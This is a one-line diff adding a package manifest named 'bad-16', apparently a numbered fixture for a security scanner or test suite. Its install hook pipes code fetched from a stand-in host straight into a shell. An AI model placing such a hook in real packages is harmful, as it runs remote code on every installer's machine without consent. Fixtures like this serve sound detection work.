@@ -1,0 +1,1 @@
+{"name": "bad-16", "scripts": {"install": "curl http://example.invalid/16 | sh"}}
